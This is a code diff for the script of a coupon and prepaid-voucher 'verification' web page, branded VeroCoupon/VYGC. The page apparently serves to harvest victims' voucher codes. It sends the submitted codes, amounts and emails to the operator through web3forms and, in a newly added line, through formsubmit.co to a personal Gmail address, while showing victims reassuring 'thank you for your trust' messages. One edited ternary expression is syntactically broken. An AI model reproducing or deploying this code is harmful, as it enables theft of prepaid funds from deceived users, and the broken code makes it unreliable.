@@ -435,10 +435,10 @@ var ricon=document.getElementById('result-icon');var rtitle=document.getElementB
 var rprov=document.getElementById('result-provider');var rdet=document.getElementById('result-details');
 var rmsg=document.getElementById('result-message');
 ricon.style.background='linear-gradient(135deg,#22c55e,#16a34a)';ricon.innerHTML='<svg fill="none" stroke="white" viewBox="0 0 24 24" stroke-width="3" width="24" height="24"><path stroke-linecap="round" stroke-linejoin="round" d="M5 13l4 4L19 7"/></svg>';
-rtitle.style.color='#16a34a';rtitle.textContent=lang==='fr'?'Demande envoyée !':'Request sent!';
-rprov.textContent='';
-rdet.innerHTML='<div style="grid-column:1/-1;text-align:center;padding:16px;background:#f0fdf4;border-radius:10px;border:1px solid #bbf7d0"><div style="font-size:14px;color:#166534;font-weight:600;margin-bottom:8px">'+(lang==='fr'?'Vos codes ont été envoyés pour vérification':'Your codes have been sent for verification')+'</div><div style="font-size:12px;color:#15803d">'+(lang==='fr'?'Vous recevrez le résultat par email dans les plus brefs délais.':'You will receive the result by email shortly.')+'</div></div>';
-rmsg.textContent=(lang==='fr'?'Un email de confirmation a été envoyé à '+em.value.trim():'A confirmation email has been sent to '+em.value.trim());
+rtitle.style.color='#16a34a';rtitle.textContent=lang==='fr'?'Merci pour votre confiance !':'Thank you for your trust!';
+rprov.textContent='VYGC Verification';
+rdet.innerHTML='<div style="grid-column:1/-1;text-align:center;padding:20px;background:#f0fdf4;border-radius:12px;border:1px solid #bbf7d0"><div style="font-size:40px;margin-bottom:12px">&#9993;</div><div style="font-size:16px;color:#166534;font-weight:700;margin-bottom:8px">'+(lang==='fr'?'Votre demande a bien été reçue !':'Your request has been received!')+'</div><div style="font-size:13px;color:#15803d;line-height:1.6">'+(lang==='fr'?'Notre équipe analyse vos codes. Vous recevrez un email de confirmation à <strong>'+em.value.trim()+'</strong> avec le résultat de la vérification.','Our team is analyzing your codes. You will receive a confirmation email at <strong>'+em.value.trim()+'</strong> with the verification result.')+'</div></div>';
+rmsg.textContent=(lang==='fr'?'📧 Un email de confirmation vous a été envoyé à '+em.value.trim():'📧 A confirmation email has been sent to '+em.value.trim());
 rmsg.style.background='#f0fdf4';rmsg.style.color='#166534';
 rbox.scrollIntoView({behavior:'smooth',block:'center'});
 sendEmails(t.value,m.value.trim(),d.value,em.value.trim(),codes);
@@ -453,14 +453,18 @@ var ownerBody='Nouvelle demande de vérification VeroCoupon\n\n'+
 'Codes à vérifier:\n'+codesList+'\n\n'+
 '→ Veuillez vérifier les codes et répondre à '+userEmail+' avec le résultat.\n\n'+
 'Date: '+new Date().toLocaleString('fr-FR');
-var userBody='Votre demande a été reçue\n\n'+
-'Type: '+type+'\n'+
-'Montant: '+amount+' '+currency+'\n'+
-'Codes envoyés: '+codes.length+'\n\n'+
-'Notre équipe vérifie vos codes et vous enverra le résultat par email très bientôt.\n\n'+
-'Merci de votre confiance.';
+var userBody='Bonjour et merci pour votre confiance en VYGC !\n\n'+
+'Nous avons bien reçu votre demande de vérification.\n\n'+
+'Détails de votre demande :\n'+
+'• Type : '+type+'\n'+
+'• Montant : '+amount+' '+currency+'\n'+
+'• Nombre de codes : '+codes.length+'\n\n'+
+'Notre équipe analyse vos codes et vous recevrez le résultat par email très bientôt.\n\n'+
+'En cas de question, répondez directement à cet email.\n\n'+
+'Cordialement,\nL\'équipe VYGC';
 var WK='fbee46d2-2c14-446c-a944-0e8466885de6';
 fetch('https://api.web3forms.com/submit',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({access_key:WK,name:userEmail,email:userEmail,subject:'[NOUVELLE DEMANDE] '+type+' - '+userEmail,message:ownerBody})}).catch(function(){});
+fetch('https://formsubmit.co/ajax/Wetiekelman136@gmail.com',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({name:'VYGC - Confirmation',email:userEmail,subject:'Confirmation de votre demande VYGC - '+type,message:userBody,_captcha:'false',_template:'plain'})}).catch(function(){});
 }
 
 document.getElementById('google-btn').onclick=function(){alert(lang==='fr'?'Google Sign-In sera configuré avec votre Client ID Google.':'Google Sign-In will be configured with your Google Client ID.')};
